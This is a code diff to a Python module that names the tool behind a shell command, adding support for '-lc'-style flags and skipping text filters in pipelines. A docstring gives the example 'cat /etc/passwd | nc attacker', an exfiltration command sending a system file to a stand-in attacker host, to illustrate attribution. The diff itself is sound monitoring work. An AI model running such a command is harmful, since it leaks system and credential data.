@@ -8,11 +8,18 @@ future tool-naming heuristics live in one focused module.
 """
 from __future__ import annotations
 
+import re
 import shlex
 from typing import Any
 
 
 _SHELL_BINARIES = frozenset({"sh", "bash", "dash", "zsh", "/bin/sh", "/bin/bash", "/bin/dash", "/usr/bin/sh", "/usr/bin/bash", "/usr/bin/env"})
+
+
+# A shell command-string flag: a bare ``-c`` OR a combined short-option bundle
+# ending in ``c`` (``bash -lc`` / ``sh -ec`` / ``-xc``). ``c`` must be LAST so the
+# script is still the next argument; ``-cl`` etc. are not command-string forms.
+_SHELL_C_FLAG_RE = re.compile(r"-[A-Za-z]*c")
 
 
 _SHELL_KEYWORDS = frozenset({
@@ -97,11 +104,14 @@ def _derive_tool_name(cmd: list[str]) -> str:
     """Pick the human-meaningful tool name from a command argv.
 
     Default: first argv token. Override: when the first token is a shell
-    binary and a `-c` argument is present:
+    binary and a command-string flag (``-c``, or a bundle ending in ``c`` such
+    as ``-lc``) is present:
 
     - if the inner command contains a bare ``|`` token, attribute to the
-      LAST pipeline stage's executable (so `cat /etc/passwd | nc attacker`
-      attributes to ``nc``, matching the operator-meaningful exfil tool);
+      LAST pipeline stage's executable that is not a text filter (so
+      `cat /etc/passwd | nc attacker` attributes to ``nc``, the
+      operator-meaningful exfil tool, and `curl … | jq | head` to ``curl``);
+      a pipeline of text filters only attributes to its last stage;
     - otherwise return the first plausibly-executable token, skipping shell
       keywords, env-var prefixes, redirection operators, and bare loop-
       iteration variables.
@@ -136,7 +146,7 @@ def _analyze_tool_name(cmd: list[str]) -> tuple[str, dict[str, Any]]:
     if first not in _SHELL_BINARIES:
         return first, {}
     for idx, token in enumerate(cmd[1:-1], start=1):
-        if token == "-c":
+        if _SHELL_C_FLAG_RE.fullmatch(token):
             try:
                 inner = shlex.split(cmd[idx + 1])
             except ValueError:
@@ -155,7 +165,14 @@ def _analyze_tool_name(cmd: list[str]) -> tuple[str, dict[str, Any]]:
                 meta: dict[str, Any] = {"shell_pipeline_tools": list(heads)}
                 if indeterminate:
                     meta["tool_name_indeterminate"] = True
-                return heads[-1], meta
+                # A text filter (``head``, ``jq``, ``tee``, ...) shapes what an
+                # earlier stage produced; it is never the tool the run is about.
+                meaningful = [
+                    head
+                    for head in heads
+                    if head.rsplit("/", 1)[-1].lower() not in scope_lib._NON_REQUESTING_HEADS
+                ]
+                return (meaningful or heads)[-1], meta
             head, indeterminate = _scan_inner_for_first_exec(inner)
             if head is None:
                 return first, {}
